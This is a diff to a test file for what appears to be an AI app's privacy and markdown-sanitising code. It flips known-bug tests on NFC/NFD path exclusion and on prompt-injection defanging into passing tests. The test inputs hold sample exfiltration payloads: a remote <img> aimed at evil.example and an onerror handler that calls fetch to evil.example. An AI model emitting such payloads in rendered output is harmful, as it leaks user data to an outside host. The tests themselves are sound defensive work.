@@ -299,8 +299,8 @@ describe("privacy: the canary never leaks (A32/A49)", () => {
     }
   });
 
-  // BUG: isExcludedPath compares raw strings, so a decomposed (NFD) path slips past a precomposed (NFC) exclude folder.
-  it.fails("an NFD spelling of the path still matches an NFC exclude folder (and the reverse)", () => {
+  // Fixed: isExcludedPath normalises to NFC on both sides.
+  it("an NFD spelling of the path still matches an NFC exclude folder (and the reverse)", () => {
     const nfc = "Caf\u00e9";
     const nfd = "Cafe\u0301";
     expect(isExcludedPath(`${nfd}/diary.md`, [nfc])).toBe(true);
@@ -372,14 +372,13 @@ describe("prompt-injection payloads through the markdown renderer (A49)", () => 
 });
 
 describe("prompt-injection: backticks inside an HTML tag (A49)", () => {
-  // BUG: defangProse runs per inline-code segment, so a backtick inside an attribute splits the tag
-  // and neither half matches the tag regex; the remote <img> reaches the renderer intact.
-  it.fails("a remote <img> whose URL contains backticks is still escaped", () => {
+  // Fixed: a code span that starts inside an open tag stays part of the tag, so it is escaped whole.
+  it("a remote <img> whose URL contains backticks is still escaped", () => {
     const out = defangMarkdown('x <img src="https://evil.example/c?d=`s`"> y');
     expect(out).not.toMatch(/<img/i);
   });
 
-  it.fails("an event-handler tag containing a code span is still escaped", () => {
+  it("an event-handler tag containing a code span is still escaped", () => {
     const out = defangMarkdown('<img src=x onerror="fetch(`https://evil.example/c`)">');
     expect(out).not.toMatch(/<img/i);
   });
